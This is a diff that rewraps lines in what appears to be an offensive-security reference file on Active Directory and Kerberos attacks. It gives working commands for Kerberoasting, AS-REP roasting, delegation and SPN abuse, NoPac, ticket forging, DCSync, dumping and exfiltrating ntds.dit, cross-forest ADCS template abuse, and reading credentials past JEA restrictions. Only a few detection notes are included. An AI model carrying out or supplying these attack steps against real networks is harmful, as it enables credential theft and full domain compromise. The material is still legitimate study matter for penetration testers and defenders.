@@ -4,7 +4,8 @@
 
 ## Kerberoasting
 
-Request TGS for any SPN-set user → crack RC4 ticket offline. No special privilege needed.
+Request TGS for any SPN-set user → crack RC4 ticket offline. No special
+privilege needed.
 
 ```bash
 # impacket (Linux)
@@ -23,13 +24,16 @@ hashcat -m 19700 kerberoast.txt rockyou.txt   # if AES256 enforced
 Get-DomainUser -SPN | Where admincount -eq 1 | Select samaccountname, serviceprincipalname
 ```
 
-**RC4 vs AES256**: RC4 (etype 23) cracks faster; AES256 (etype 18) much slower. If target enforces AES, crack time increases significantly. Check: `Get-DomainUser -SPN -Properties msDS-SupportedEncryptionTypes`.
+**RC4 vs AES256**: RC4 (etype 23) cracks faster; AES256 (etype 18) much slower.
+If target enforces AES, crack time increases significantly. Check:
+`Get-DomainUser -SPN -Properties msDS-SupportedEncryptionTypes`.
 
 ---
 
 ## AS-REP Roasting
 
-Users with `DONT_REQ_PREAUTH` flag set expose encrypted TGT without authentication.
+Users with `DONT_REQ_PREAUTH` flag set expose encrypted TGT without
+authentication.
 
 ```bash
 # impacket — no creds needed if user list known
@@ -49,7 +53,9 @@ hashcat -m 18200 asrep.txt rockyou.txt
 
 ## Unconstrained Delegation abuse
 
-Computer/service configured with unconstrained delegation stores incoming TGTs in memory. If you control that machine, extract any TGT that authenticated to it — including DC machine account (→ DCSync).
+Computer/service configured with unconstrained delegation stores incoming TGTs
+in memory. If you control that machine, extract any TGT that authenticated to it
+— including DC machine account (→ DCSync).
 
 ```bash
 # Find unconstrained delegation computers
@@ -75,7 +81,8 @@ impacket-secretsdump -k -no-pass domain.local/dc$@<dc_ip>  # DCSync
 
 ## Constrained Delegation abuse
 
-Service configured for constrained delegation can request S4U2Proxy TGS on behalf of any user for specific target services — even Domain Admin.
+Service configured for constrained delegation can request S4U2Proxy TGS on
+behalf of any user for specific target services — even Domain Admin.
 
 ```bash
 # Find constrained delegation accounts
@@ -102,15 +109,24 @@ impacket-getST -spn HTTP/<target_fqdn> -impersonate administrator -altservice CI
   /msdsspn:HTTP/<target> /altservice:cifs/<target> /ptt
 ```
 
-**Clock skew**: Kerberos operations fail with `KRB_AP_ERR_SKEW` if client clock differs >5 min from DC. See `[references/kerberos-time-skew.md](kerberos-time-skew.md)` for `libfaketime` bypass workflows and active syncing.
+**Clock skew**: Kerberos operations fail with `KRB_AP_ERR_SKEW` if client clock
+differs >5 min from DC. See
+`[references/kerberos-time-skew.md](kerberos-time-skew.md)` for `libfaketime`
+bypass workflows and active syncing.
 
 ---
 
 ## SPN Jacking (SPN Hijacking via WriteSPN)
 
-When an account has Constrained Delegation to a specific SPN (e.g., `HTTP/WEB01.domain.local`) and you control a principal with **WriteSPN** (Validated Write to servicePrincipalName) on both the current SPN holder and a higher-value target:
+When an account has Constrained Delegation to a specific SPN (e.g.,
+`HTTP/WEB01.domain.local`) and you control a principal with **WriteSPN**
+(Validated Write to servicePrincipalName) on both the current SPN holder and a
+higher-value target:
 
-**Concept**: Move the target SPN from machine A to machine B. The KDC resolves SPNs at request time — if `HTTP/WEB01.domain.local` is now on DC01$, S4U2Proxy encrypts the TGS with DC01$'s key. Use `-altservice` to rewrite to `CIFS/DC01.domain.local`.
+**Concept**: Move the target SPN from machine A to machine B. The KDC resolves
+SPNs at request time — if `HTTP/WEB01.domain.local` is now on DC01$, S4U2Proxy
+encrypts the TGS with DC01$'s key. Use `-altservice` to rewrite to
+`CIFS/DC01.domain.local`.
 
 ```bash
 # Prerequisites:
@@ -152,19 +168,28 @@ bloodyAD -u attacker -p pass -d domain.local --host <dc_ip> set object 'DC01$' s
 
 **Key details**:
 
-- AD enforces SPN uniqueness — must REMOVE from source before ADD to destination (otherwise `constraintViolation`)
-- WriteSPN = Validated Write to `servicePrincipalName` attribute (commonly granted to groups managing computer objects)
-- The KCD account's `msDS-AllowedToDelegateTo` doesn't change — only the SPN-to-account mapping moves
-- `-altservice` works because the ticket's service class (`sname` field) is in the unencrypted ticket portion; the encrypted part uses the target account's key regardless of service class
-- Protocol Transition (`TrustedToAuthForDelegation`) on the KCD account enables S4U2Self without a forwardable TGT from the impersonated user
+- AD enforces SPN uniqueness — must REMOVE from source before ADD to destination
+  (otherwise `constraintViolation`)
+- WriteSPN = Validated Write to `servicePrincipalName` attribute (commonly
+  granted to groups managing computer objects)
+- The KCD account's `msDS-AllowedToDelegateTo` doesn't change — only the
+  SPN-to-account mapping moves
+- `-altservice` works because the ticket's service class (`sname` field) is in
+  the unencrypted ticket portion; the encrypted part uses the target account's
+  key regardless of service class
+- Protocol Transition (`TrustedToAuthForDelegation`) on the KCD account enables
+  S4U2Self without a forwardable TGT from the impersonated user
 
-**Detection**: Event ID 4742 (computer account modified) with `servicePrincipalName` attribute change on a Domain Controller object.
+**Detection**: Event ID 4742 (computer account modified) with
+`servicePrincipalName` attribute change on a Domain Controller object.
 
 ---
 
 ## Resource-Based Constrained Delegation (RBCD)
 
-If you have `GenericWrite`/`GenericAll` on a computer object → add controlled computer account to `msDS-AllowedToActOnBehalfOfOtherIdentity` → impersonate any user to that computer.
+If you have `GenericWrite`/`GenericAll` on a computer object → add controlled
+computer account to `msDS-AllowedToActOnBehalfOfOtherIdentity` → impersonate any
+user to that computer.
 
 ```bash
 # Step 1: Create new machine account (or use existing controlled account)
@@ -204,7 +229,8 @@ klist   # Windows built-in
 
 ## Overpass-the-Hash (Pass-the-Key)
 
-Convert NTLM hash → Kerberos TGT. Useful when NTLM is blocked but Kerberos is allowed.
+Convert NTLM hash → Kerberos TGT. Useful when NTLM is blocked but Kerberos is
+allowed.
 
 ```bash
 # impacket
@@ -221,7 +247,9 @@ impacket-psexec -k -no-pass domain.local/user@<target>
 
 ## Diamond Ticket
 
-Modifies a legitimate TGT instead of forging one from scratch. More stealthy than Golden Ticket because the ticket has a real creation timestamp, valid PA-DATA, and matches Kerberos policy values.
+Modifies a legitimate TGT instead of forging one from scratch. More stealthy
+than Golden Ticket because the ticket has a real creation timestamp, valid
+PA-DATA, and matches Kerberos policy values.
 
 **Requirements**: `krbtgt` AES256 key + any valid domain credential.
 
@@ -263,15 +291,18 @@ Modifies a legitimate TGT instead of forging one from scratch. More stealthy tha
 
 ## NoPac / sAMAccountName Spoofing (CVE-2021-42278 + CVE-2021-42287)
 
-Escalates from any domain user to Domain Admin by exploiting how KDC resolves machine account names.
+Escalates from any domain user to Domain Admin by exploiting how KDC resolves
+machine account names.
 
 **Mechanism**:
 
 1. Create a machine account (default: any user can create up to 10)
-2. Rename machine account's sAMAccountName to match DC name (without trailing `$`)
+2. Rename machine account's sAMAccountName to match DC name (without trailing
+   `$`)
 3. Request TGT for the spoofed name
 4. Rename machine account back to original
-5. Request TGS using the TGT — KDC can't find the account, appends `$`, finds DC account → grants DC-level access
+5. Request TGS using the TGT — KDC can't find the account, appends `$`, finds DC
+   account → grants DC-level access
 
 ```bash
 # Automated exploitation (noPac.py)
@@ -301,13 +332,15 @@ impacket-secretsdump -k -no-pass domain.local/administrator@<dc_fqdn>
 crackmapexec ldap <dc_ip> -u user -p pass -M maq
 ```
 
-**Detection**: Event ID 4741 (computer account created) + 4742 (account modified) in quick succession.
+**Detection**: Event ID 4741 (computer account created) + 4742 (account
+modified) in quick succession.
 
 ---
 
 ## Kerberos Double-Hop Problem — Workarounds
 
-When using WinRM/PSRemoting, Kerberos tickets are not forwarded to the second hop (e.g., querying LDAP from a remote session). Workarounds:
+When using WinRM/PSRemoting, Kerberos tickets are not forwarded to the second
+hop (e.g., querying LDAP from a remote session). Workarounds:
 
 ```powershell
 # Workaround 1: PSCredential object (explicit credentials)
@@ -334,9 +367,11 @@ See `active-directory-technique` SKILL.md §Phase 6.
 Key material:
 
 - **Golden**: `krbtgt` NTLM hash + domain SID → forge any TGT
-- **Silver**: service account NTLM hash + domain SID → forge TGS for that service
+- **Silver**: service account NTLM hash + domain SID → forge TGS for that
+  service
 
-Golden ticket persists even after password reset (krbtgt needs two resets to invalidate).
+Golden ticket persists even after password reset (krbtgt needs two resets to
+invalidate).
 
 ---
 
@@ -371,20 +406,72 @@ impacket-secretsdump -k -no-pass domain.local/<dc_hostname>$@<dc_fqdn>
 
 ## Cross-forest ops from a constrained pivot (network-logon jumphost over a tunnel)
 
-Real-case shape: operator reaching realm B only through a pivot — a WinRM **network logon** on a jumphost in realm A, with targets in trusted realm B reachable only via that jumphost, usually over a tunnel. If that tunnel is slow or short-lived (see `offensive-tools/network/chisel` — often the target/lab network, not your transport), prefer the offline variants below. Recurring walls and fixes:
+Real-case shape: operator reaching realm B only through a pivot — a WinRM
+**network logon** on a jumphost in realm A, with targets in trusted realm B
+reachable only via that jumphost, usually over a tunnel. If that tunnel is slow
+or short-lived (see `offensive-tools/network/chisel` — often the target/lab
+network, not your transport), prefer the offline variants below. Recurring walls
+and fixes:
 
-- **A network-logon jumphost cannot inject or delegate tickets.** Rubeus `ptt`/`createnetonly` fail there (`LsaLookupAuthenticationPackage Error 1450`; or .NET SSPI `cannot generate SSPI context`) — the WinRM session holds only its inbound service ticket, no delegatable TGT. Do Kerberos in **userland** (impacket reads a ccache, no LSA) or move the ticket-consuming step to a **non-network-logon** (scheduled-task BATCH logon, or a host you hold interactively).
+- **A network-logon jumphost cannot inject or delegate tickets.** Rubeus
+  `ptt`/`createnetonly` fail there (`LsaLookupAuthenticationPackage Error 1450`;
+  or .NET SSPI `cannot generate SSPI context`) — the WinRM session holds only
+  its inbound service ticket, no delegatable TGT. Do Kerberos in **userland**
+  (impacket reads a ccache, no LSA) or move the ticket-consuming step to a
+  **non-network-logon** (scheduled-task BATCH logon, or a host you hold
+  interactively).
 
-- **Explicit credentials bypass the double-hop without CredSSP/RunAs.** From the jumphost, `New-Object System.DirectoryServices.DirectoryEntry("LDAP://<dcB>/<dn>","<domB>\<user>","<pw>")` and `Invoke-Command -ComputerName <hostB> -Credential <cred>` authenticate with FRESH creds → cross-domain LDAP **writes** and remote reads succeed where `dsacls`/current-token ADSI fail. Use `.psbase` for .NET members; set the DACL mask via `$de.psbase.Options.SecurityMasks=[DirectoryServices.SecurityMasks]::Dacl`. Add a **foreign SID** to a group with `Set-ADObject -Add @{member="<SID=<hexsid>>"}` — the `<SID=hex>` extended form makes the DC auto-create the ForeignSecurityPrincipal; a raw FSP-DN add fails `noSuchObject` and explicit FSP create is `Access denied` for low-priv.
+- **Explicit credentials bypass the double-hop without CredSSP/RunAs.** From the
+  jumphost, `New-Object
+  System.DirectoryServices.DirectoryEntry("LDAP://<dcB>/<dn>","<domB>\<user>","<pw>")`
+  and `Invoke-Command -ComputerName <hostB> -Credential <cred>` authenticate
+  with FRESH creds → cross-domain LDAP **writes** and remote reads succeed where
+  `dsacls`/current-token ADSI fail. Use `.psbase` for .NET members; set the DACL
+  mask via
+  `$de.psbase.Options.SecurityMasks=[DirectoryServices.SecurityMasks]::Dacl`.
+  Add a **foreign SID** to a group with `Set-ADObject -Add
+  @{member="<SID=<hexsid>>"}` — the `<SID=hex>` extended form makes the DC
+  auto-create the ForeignSecurityPrincipal; a raw FSP-DN add fails
+  `noSuchObject` and explicit FSP create is `Access denied` for low-priv.
 
-- **Rubeus `s4u` internal `asktgt` fails `KDC_ERR_ETYPE_NOTSUPP` on AES-only realms.** Feed a pre-minted TGT instead of `/user`+`/aes256`: `Rubeus.exe s4u /ticket:<base64 TGT> /impersonateuser:<victim> /msdsspn:<spn> /ptt`. Mint the TGT with impacket `getTGT -aesKey` first (convert ccache→kirbi→base64 with `ticketConverter`).
+- **Rubeus `s4u` internal `asktgt` fails `KDC_ERR_ETYPE_NOTSUPP` on AES-only
+  realms.** Feed a pre-minted TGT instead of `/user`+`/aes256`: `Rubeus.exe s4u
+  /ticket:<base64 TGT> /impersonateuser:<victim> /msdsspn:<spn> /ptt`. Mint the
+  TGT with impacket `getTGT -aesKey` first (convert ccache→kirbi→base64 with
+  `ticketConverter`).
 
-- **MSSQL S4U needs the port-SPN.** .NET SqlClient requests `MSSQLSvc/<host>:1433`, but the registered SPN is `mssqlsvc/<host>` (no port) → add `/altservice:MSSQLSvc/<host>:1433`. impacket `mssqlclient -k` uses the no-port SPN directly.
+- **MSSQL S4U needs the port-SPN.** .NET SqlClient requests
+  `MSSQLSvc/<host>:1433`, but the registered SPN is `mssqlsvc/<host>` (no port)
+  → add `/altservice:MSSQLSvc/<host>:1433`. impacket `mssqlclient -k` uses the
+  no-port SPN directly.
 
-- **Cross-realm `getST`/`getTGT` routing over a loopback tunnel.** Do NOT pass `-dc-ip` (it pins every leg to one KDC → `KDC_ERR_WRONG_REALM`). Let krb5.conf route and map the foreign realm + DC names to the tunnel loopback in `/etc/hosts`, FQDN first: `127.0.0.1 dcB.realmB realmB REALMB` — impacket resolves the referral KDC by **realm name**, so the name must point at the tunnel.
+- **Cross-realm `getST`/`getTGT` routing over a loopback tunnel.** Do NOT pass
+  `-dc-ip` (it pins every leg to one KDC → `KDC_ERR_WRONG_REALM`). Let krb5.conf
+  route and map the foreign realm + DC names to the tunnel loopback in
+  `/etc/hosts`, FQDN first: `127.0.0.1 dcB.realmB realmB REALMB` — impacket
+  resolves the referral KDC by **realm name**, so the name must point at the
+  tunnel.
 
-- **Prefer offline IFM over network DCSync when the tunnel is slow or short-lived.** As local admin on the target DC: `reg save HKLM\SYSTEM` + `ntdsutil "ac i ntds" "ifm" "create full <dir>" q q` (or `reg save` the hive), exfil, then `secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL`. Avoids a long DRSUAPI session over a tunnel that may stall or drop.
+- **Prefer offline IFM over network DCSync when the tunnel is slow or
+  short-lived.** As local admin on the target DC: `reg save HKLM\SYSTEM` +
+  `ntdsutil "ac i ntds" "ifm" "create full <dir>" q q` (or `reg save` the hive),
+  exfil, then `secretsdump.py -ntds ntds.dit -system SYSTEM LOCAL`. Avoids a
+  long DRSUAPI session over a tunnel that may stall or drop.
 
-- **Cross-forest ADCS ESC4** with `certipy template -write-default-configuration` often fails `KDC_ERR_WRONG_REALM` building the cross-forest HOST ticket. Instead set the template directly with a cross-realm `ldap/<ca-dc>` context: `bloodyAD -k -d <ownDom> -u <ca-manager> --host <ca-dc> set object '<template-dn>' msPKI-Certificate-Name-Flag -v -1577058303` then `... add genericAll '<template-dn>' '<enroller>'` (the manual flag alone yields `CERTSRV_E_TEMPLATE_DENIED` — you also need the Enroll ACE). `certipy req` needs `-target-ip <reachable-ca-ip>` when the CA's RPC endpoint resolves to an unreachable internal NIC.
+- **Cross-forest ADCS ESC4** with `certipy template
+  -write-default-configuration` often fails `KDC_ERR_WRONG_REALM` building the
+  cross-forest HOST ticket. Instead set the template directly with a cross-realm
+  `ldap/<ca-dc>` context: `bloodyAD -k -d <ownDom> -u <ca-manager> --host
+  <ca-dc> set object '<template-dn>' msPKI-Certificate-Name-Flag -v -1577058303`
+  then `... add genericAll '<template-dn>' '<enroller>'` (the manual flag alone
+  yields `CERTSRV_E_TEMPLATE_DENIED` — you also need the Enroll ACE). `certipy
+  req` needs `-target-ip <reachable-ca-ip>` when the CA's RPC endpoint resolves
+  to an unreachable internal NIC.
 
-- **JEA `RestrictedRemoteServer` / ConstrainedLanguage file read** (default 8 cmdlets, no FileSystem provider, no `Get-Content`): read any file the RunAs identity can access via the filesystem **variable namespace** — `${C:\path\to\file}` — a core-language read needing no cmdlet or provider. Prime loot: the RunAs account's PSReadLine `...\PSReadLine\ConsoleHost_history.txt` (admins paste `ConvertTo-SecureString` one-liners there).
+- **JEA `RestrictedRemoteServer` / ConstrainedLanguage file read** (default 8
+  cmdlets, no FileSystem provider, no `Get-Content`): read any file the RunAs
+  identity can access via the filesystem **variable namespace** —
+  `${C:\path\to\file}` — a core-language read needing no cmdlet or provider.
+  Prime loot: the RunAs account's PSReadLine
+  `...\PSReadLine\ConsoleHost_history.txt` (admins paste
+  `ConvertTo-SecureString` one-liners there).
